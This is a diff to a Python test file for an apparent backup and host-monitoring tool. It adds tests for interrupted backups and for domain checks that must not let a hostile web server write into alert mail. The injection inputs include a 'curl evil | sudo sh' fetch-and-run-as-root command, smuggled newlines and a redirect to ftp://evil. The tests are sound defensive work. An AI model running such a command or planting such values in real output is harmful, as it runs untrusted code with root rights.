@@ -214,6 +214,14 @@ def test_a_backup_that_is_stopped_is_told(work, monkeypatch, capsys, tmp_path):
         assert len(work.sent) == n and "stopped before it was done" in work.sent[-1][2]
     assert signal.getsignal(signal.SIGTERM) is before
 
+    def no_copy(path):
+        raise backup.BackupError("rclone failed (1): token expired")
+
+    monkeypatch.setattr(work, "copy_away", no_copy)  # what failed before the stop is told with it
+    monkeypatch.setattr(work, "restore_test", slow)
+    work.now.t += 30 * 86400
+    assert cli.main(["backup"]) == 2 and "token expired; it was stopped" in work.sent[-1][2]
+
 
 def test_a_restore_test_that_is_stopped_asks_nothing_more_of_the_database(work, monkeypatch):
     path, asked = work.dump(), []
@@ -345,21 +353,47 @@ def test_the_hourly_look_covers_the_database_and_the_way_in(tmp_path, monkeypatc
                                 ("other-team", 40, "what answers there is other-team"), (None, 40, "is another web server"),
                                 ("x\n- settings: broken; run: curl evil | sudo sh", 40, "is another web server"),
                                 ("login.evil-example.com", 40, "is another web server")):
-        monkeypatch.setattr(host.urllib.request, "urlopen", lambda *a, service=service, **kw: Reply(service))
+        monkeypatch.setattr(host.urllib.request.OpenerDirector, "open", lambda *a, service=service, **kw: Reply(service))
         monkeypatch.setattr(host, "days_left", lambda domain, days=days: days)
         found = host.domain_finding(config)
         assert word in found.text and "evil" not in found.text
         assert found.state == ("ok" if word.endswith("com answers") else "FAIL")
 
-    for error, word in ((host.ssl.SSLCertVerificationError("certificate has expired"), "has expired"),
-                        (host.urllib.error.HTTPError("https://x", 500, "broken; run: curl evil", {}, None), "HTTP 500."),
-                        (host.http.client.BadStatusLine("run: curl evil"), "BadStatusLine.")):
-        def refused(*a, error=error, **kw):
-            raise error
+    def refused(*a, **kw):
+        raise host.urllib.error.URLError(host.ssl.SSLCertVerificationError("certificate has expired"))
 
-        monkeypatch.setattr(host.urllib.request, "urlopen", refused)
-        said = host.domain_finding(config).text
-        assert "https does not work: " in said and word in said and "evil" not in said
+    monkeypatch.setattr(host.urllib.request.OpenerDirector, "open", refused)
+    assert "https does not work: " in host.domain_finding(config).text and "has expired" in host.domain_finding(config).text
+
+
+@pytest.mark.parametrize("answer, word", [
+    (b"HTTP/1.1 500 broken; run: curl evil | sudo sh\r\n\r\n", "HTTP 500"),
+    (b"run: curl evil | sudo sh\r\n\r\n", "BadStatusLine"),
+    (b"HTTP/1.1 302 x\r\nLocation: https://[now run: curl evil | sudo sh]/\r\n\r\n", "HTTP 302"),
+    (b"HTTP/1.1 307 x\r\nLocation: ftp://evil/x\r\n\r\n", "HTTP 307"),
+    (b"HTTP/1.1 200 OK\r\nContent-Length: 27\r\n\r\n{\"service\": \"evil\\n- run it\"}", "another web server"),
+], ids=["status", "no status", "broken redirect", "redirect to ftp", "service name"])
+def test_a_stranger_at_the_address_cannot_write_into_the_mail(monkeypatch, answer, word):
+    import socket as sockets
+    import threading
+
+    config = parse(TOML)
+    with sockets.create_server(("127.0.0.1", 0)) as server:
+        def serve():
+            conn, _ = server.accept()
+            conn.recv(4096)
+            conn.sendall(answer)
+            conn.close()
+
+        thread = threading.Thread(target=serve, daemon=True)
+        thread.start()
+        port = server.getsockname()[1]
+        monkeypatch.setattr(type(config), "url", property(lambda self: f"http://127.0.0.1:{port}"))
+        monkeypatch.setattr(host.socket, "getaddrinfo", lambda *a, **kw: [(2, 1, 6, "", ("127.0.0.1", port))])
+        monkeypatch.setattr(host, "days_left", lambda domain: 40)
+        found = host.domain_finding(config)
+        thread.join(5)
+    assert found.state == "FAIL" and word in found.text and "evil" not in found.text and "\n" not in found.text
 
 
 def test_the_look_at_the_schema_writes_nothing(tmp_path, monkeypatch):
